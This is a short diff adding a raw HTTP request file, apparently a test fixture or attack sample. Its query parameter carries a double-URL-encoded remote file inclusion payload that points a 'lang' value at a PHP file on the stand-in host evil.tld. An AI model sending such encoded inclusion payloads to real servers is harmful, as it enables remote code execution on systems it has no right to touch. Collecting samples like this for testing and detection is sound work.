@@ -1,0 +1,4 @@
+GET /a?id=lang%253Dhttp%253A%252F%252Fevil.tld%252Flang.php HTTP/1.1
+Host: demo.example.com
+Connection: close
+
